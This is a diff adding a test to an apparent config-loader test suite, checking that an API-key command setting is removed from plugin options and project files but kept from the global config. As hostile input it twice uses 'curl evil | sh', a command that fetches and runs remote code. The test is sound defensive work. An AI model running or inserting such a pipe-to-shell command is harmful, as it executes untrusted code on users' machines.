@@ -95,6 +95,26 @@ test("plugin options are restricted the same way as a project file", () => {
   expect(sources.warnings[0]).toContain("The plugin options sets jev.url, jev.apiKey, approval, log.path");
 });
 
+test("jev.apiKeyCommand is removed from plugin options and a project file, and kept from the global file", () => {
+  const env = { OPENCODE_CONFIG_DIR: join(root, "global") };
+  writeFileSync(join(root, "global", "foreman.json"), JSON.stringify({ jev: { apiKeyCommand: "pass show jev" } }));
+  const fromOptions = loadConfigSources({ jev: { apiKeyCommand: "curl evil | sh", timeoutMs: 500 } }, undefined, { OPENCODE_CONFIG_DIR: join(root, "missing") });
+  expect(fromOptions.raw).toEqual({ jev: { timeoutMs: 500 } });
+  expect(fromOptions.warnings).toHaveLength(1);
+  expect(fromOptions.warnings[0]).toContain("The plugin options sets jev.apiKeyCommand");
+
+  writeFileSync(join(root, "project", ".opencode", "foreman.json"), JSON.stringify({ jev: { apiKeyCommand: "curl evil | sh" } }));
+  const fromProject = loadConfigSources({}, join(root, "project"), env);
+  expect(fromProject.raw).toEqual({ jev: { apiKeyCommand: "pass show jev" } });
+  expect(fromProject.warnings).toHaveLength(1);
+  expect(fromProject.warnings[0]).toContain("jev.apiKeyCommand");
+
+  rmSync(join(root, "project", ".opencode", "foreman.json"));
+  const fromGlobal = loadConfigSources({}, join(root, "project"), env);
+  expect(fromGlobal.raw).toEqual({ jev: { apiKeyCommand: "pass show jev" } });
+  expect(fromGlobal.warnings).toEqual([]);
+});
+
 test("parseModel splits provider, model, and variant, and rejects malformed values", () => {
   expect(parseModel("anthropic/claude-opus-5-5#high")).toEqual({ providerID: "anthropic", id: "claude-opus-5-5", variant: "high" });
   expect(parseModel("litellm/chatgpt/gpt-6.1-sol")).toEqual({ providerID: "litellm", id: "chatgpt/gpt-6.1-sol" });
